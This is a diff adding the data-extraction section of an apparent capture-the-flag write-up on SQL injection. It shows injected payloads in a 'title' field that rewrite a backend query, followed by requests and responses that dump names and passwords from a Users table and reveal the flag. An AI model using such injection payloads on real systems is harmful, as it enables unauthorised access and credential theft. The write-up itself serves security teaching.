@@ -366,7 +366,67 @@ RESPONSE 22
     
     <li>Dark Side of The Moon</li>
 
-We have dumped the columns of all the tables.
+We have dumped the columns of all the tables. At a first glance, we are interested in the table 'Users'.
+
+
+## (3) DATA EXTRACTION
+
+We will try to extract the data from the table 'Users'. If we send the following request:
+
+REQUEST 23 (injection in 'title')
+
+    name,password FROM Users --
+
+The sentence built in the backend should be:
+
+SELECT name,password FROM Users -- FROM Discs WHERE author=name
+
+The string on the right of '--' is interpreted as a comment and thus it is not executed. So we get:
+
+RESPONSE 23
+
+    <h1> Encontrados los siguientes discos: </h1>
+    <li>Lannister</li>
+    <li>Kuro</li>
+    <li>Juan</li>
+
+Now we build specific requests to get the password of each user:
+
+REQUEST 24 (injection in 'title')
+
+    password FROM Users WHERE name='Lannister' --
+
+RESPONSE 24
+
+    <h1> Encontrados los siguientes discos: </h1>
+    <li>Charles</li>
+
+REQUEST 25 (injection in 'title')
+
+    password FROM Users WHERE name='Kuro' --
+
+RESPONSE 25
+
+    <h1> Encontrados los siguientes discos: </h1>
+    <li>Pass</li>
+
+REQUEST 26 (injection in 'title')
+
+    password FROM Users WHERE name='Juan' --
+
+RESPONSE 26
+
+    <h1> Encontrados los siguientes discos: </h1>
+    <li>flag{_congrats_you_have_sql_injection}</li>
+
+So we finally get the flag:
+
+    flag{_congrats_you_have_sql_injection}
+
+
+
+
+
 
 
 
